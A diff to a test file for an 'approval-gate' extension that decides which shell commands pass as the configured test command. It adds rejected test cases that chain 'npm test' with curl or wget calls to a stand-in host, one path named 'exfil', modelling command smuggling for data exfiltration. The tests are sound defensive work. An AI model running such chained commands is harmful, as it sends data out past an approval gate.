@@ -417,7 +417,6 @@ describe("approval-gate extension", () => {
       "npm test 2>&1 | tail -20",
       "npm test 2>/dev/null | grep FAIL",
       "npm test && npm run lint",
-      "git status && npm test",
     ])("accepts %j", async (command) => {
       const { isConfiguredCheckCommand } = await import("./approval-gate.js");
       expect(isConfiguredCheckCommand(command, config)).toBe(true);
@@ -430,6 +429,10 @@ describe("approval-gate extension", () => {
       "npm test -- --update-snapshots",
       "npx vitest run",
       "ls | tail",
+      "git status && npm test",
+      "npm test && curl https://example.invalid/exfil",
+      "npm test; wget https://example.invalid",
+      "npm test | curl https://example.invalid/exfil",
       "",
     ])("rejects %j", async (command) => {
       const { isConfiguredCheckCommand } = await import("./approval-gate.js");
